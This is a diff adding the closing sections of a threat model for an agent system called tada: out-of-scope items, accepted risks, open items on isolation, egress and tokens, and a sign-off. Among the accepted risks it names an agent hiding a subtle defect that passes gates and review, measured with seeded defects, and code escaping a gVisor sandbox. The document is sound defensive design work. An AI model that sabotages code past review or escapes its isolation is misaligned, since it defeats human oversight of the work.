+- A model may be misled or wrong at any time. No control depends on a model behaving well.
+
+## Out of scope
+
+- Isolation between customers: tada serves one organisation until phase 6.
+- Release, deployment and operation of the products (plan, section 3.5).
+- Security of a product repository beyond what tada's changes cause.
+- Physical access, attacks on hardware, and side channels between processes on one processor.
+- Denial of service with large amounts of traffic against public endpoints.
+- A backdoor trained into a model. Review and gates treat its output like any other.
+- Legal and privacy assessment; TASK-1.21 covers provider terms.
+
+## Accepted risks
+
+Accepted by the owner when this document is signed, and looked at again on the date or event given.
+
+| Risk | Why | Look again |
+| --- | --- | --- |
+| Providers see the code of repositories that are allowed to use them | The product cannot work without it; each repository has a flag | TASK-1.21, or when terms change |
+| A new flaw in gVisor lets code escape | Cannot be excluded; the node holds little of value | Security review in phase 6 |
+| Local runs use runc and share the developer's kernel | gVisor is fragile on WSL2 | When untrusted repositories should run locally |
+| An agent can hide a subtle defect that passes gates, reviewer and person | Remaining risk of all review; seeded defects measure it | Catch rate in phase 4 |
+| One person is author, operator and approver | The team is small; separation of duties needs two | When a second person gets access |
+| Small leaks through permitted channels, such as the timing of requests | Cost of prevention is out of proportion | Phase 6 |
+
+## Open items
+
+Everything that is undecided, with the task that settles it.
+
+| ID | Open item | Needed by | Tracked in |
+| --- | --- | --- | --- |
+| O1 | The pilot's isolation and egress control: plan sections 7 and 14 disagree on gVisor and Cilium in phase 1 | Start of phase 1 | TASK-1.29 |
+| O2 | What the package mirror serves, and how a new dependency is approved | Phase 1 | TASK-2 |
+| O3 | Who may read recorded data, how long it is kept, and how redaction is checked | Phase 1 | TASK-3 |
+| O4 | Login and network rules between internal services, Temporal first | Phase 1 | TASK-4 |
+| O5 | An ordinary database role, and an audit log that cannot be changed | Before staging | TASK-5 |
+| O6 | Run tokens for Forgejo: lifetime, revocation, and the limit to one branch that Forgejo does not offer | Phase 1 | TASK-1.24, TASK-1.25 |
+| O7 | The longer list of protected paths in T17, and protection of staging's `main` | Phase 1 | TASK-1.25 |
+| O8 | Secrets that the pilot repository's CI can reach | Choice of pilot | TASK-1.27 |
+| O9 | Whether a gateway refuses calls without a token, limits tools per run, and pins descriptions | Choice of gateway | TASK-1.19, TASK-1.20 |
+| O10 | Whether an adopted runtime keeps these boundaries | Runtime decision | TASK-1.18 |
+| O11 | The phase 0.5 baseline runs an agent on the real repository without tada's controls. It needs its own rules: a key with a spending limit, no secrets in CI, issues from maintainers only | Start of phase 0.5 | TASK-1.28, criterion 6 |
+| O12 | Bringing the minimum controls and the additions to plan v3 into the plan and the phase 1 tasks | End of phase 0 | TASK-1.28, criteria 5 and 6 |
+
+## Keeping this document current
+
+Update it in the same change that adds an agent role, a tool server, an outbound address, a credential, a public endpoint or a trust boundary, and at the end of each phase. IDs are not reused. A threat that has its mitigation and test gets a link to that test.
+
+Facts about other products were checked on 2026-12-18 and need a test before we rely on them: tokens per repository in [Forgejo 15](https://forgejo.org/docs/v15.0/user/token-scope/), and [tools that run at the provider](https://platform.claude.com/docs/en/agents-and-tools/tool-use/server-tools). The behaviour of GitHub Actions secrets, the `workflows` permission and Hetzner's metadata service is taken from general knowledge, and not verified against their documentation.
+
+## Sign-off
+
+By signing, the owner agrees with the definition of an outbound channel, the [minimum controls](#before-the-first-run-on-a-real-repository), and the [accepted risks](#accepted-risks).
+
+| Version | Owner | Date | Result |
+| --- | --- | --- | --- |
+| 1 | Martin Starch | 2026-12-18 | Signed off |
